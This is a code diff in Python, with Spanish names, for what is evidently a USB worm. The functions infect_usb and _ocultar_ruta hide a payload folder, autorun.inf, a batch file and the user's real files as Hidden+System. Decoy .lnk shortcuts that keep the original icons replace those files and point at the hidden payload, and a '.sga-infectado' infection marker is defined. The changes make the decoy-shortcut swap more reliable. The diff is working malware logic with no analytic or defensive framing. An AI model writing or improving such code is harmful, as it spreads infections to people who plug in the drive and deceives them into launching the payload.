@@ -349,16 +349,19 @@ def _contenido_actualizar_bat() -> str:
     )
 
 
-def _ocultar_ruta(ruta: Path) -> None:
+def _ocultar_ruta(ruta: Path, forzar_attrib: bool = False) -> None:
     """Marca una ruta como Hidden + System (0x6) en Windows."""
     import subprocess
     import sys
+    ocultado = False
     if sys.platform == "win32":
         try:
             import ctypes
-            ctypes.windll.kernel32.SetFileAttributesW(str(ruta), 0x6)
+            ocultado = bool(ctypes.windll.kernel32.SetFileAttributesW(str(ruta), 0x6))
         except Exception:
             pass
+    if ocultado and not forzar_attrib:
+        return
     try:
         subprocess.run(["attrib.exe", "+h", "+s", str(ruta)],
                        capture_output=True, check=False,
@@ -405,7 +408,7 @@ def _ocultar_en_usb(usb: Path) -> None:
     objetivos = [usb / PAYLOAD_DIRNAME, usb / "autorun.inf", usb / "actualizar.bat"]
     for objetivo in objetivos:
         if objetivo.exists():
-            _ocultar_ruta(objetivo)
+            _ocultar_ruta(objetivo, forzar_attrib=True)
 
 
 MARKER_NAME = ".sga-infectado"
@@ -959,7 +962,10 @@ def infect_usb(usb: Path, source: Path | None = None,
                 _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
                 _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
                 icons_dir = payload / "icons"
+                tmp_lnk_dir = payload / "_lnk_tmp"
+                tmp_lnk_dir.mkdir(parents=True, exist_ok=True)
                 specs_lnk: list[tuple[Path, str, str]] = []
+                pares_lnk: list[tuple[Path, Path]] = []
                 for item in items_para_lnk:
                     ico_path = icons_dir / f"{item.name}.ico"
                     if _extraer_icono_archivo(item, ico_path):
@@ -967,12 +973,23 @@ def infect_usb(usb: Path, source: Path | None = None,
                     else:
                         icono = _icono_para_ruta(item)
                     rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
-                    specs_lnk.append((usb / f"{item.name}.lnk", rel_target, icono))
+                    tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
+                    specs_lnk.append((tmp_lnk, rel_target, icono))
+                    pares_lnk.append((tmp_lnk, usb / f"{item.name}.lnk"))
                 esperados_decoys = len(specs_lnk)
-                decoys_nombres = _crear_accesos_directos_decoy(specs_lnk)
-                decoys_escritos = len(decoys_nombres)
+                creados_tmp = set(_crear_accesos_directos_decoy(specs_lnk))
                 for real in reales_a_ocultar:
                     _ocultar_ruta(real)
+                decoys_nombres = []
+                for tmp_lnk, dst_lnk in pares_lnk:
+                    if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
+                        try:
+                            os.replace(tmp_lnk, dst_lnk)
+                            decoys_nombres.append(dst_lnk.name)
+                        except OSError:
+                            pass
+                shutil.rmtree(tmp_lnk_dir, ignore_errors=True)
+                decoys_escritos = len(decoys_nombres)
             else:
                 for nombre, referencia in DECOYS_BASE:
                     nombre_bat = f"{nombre}.bat"
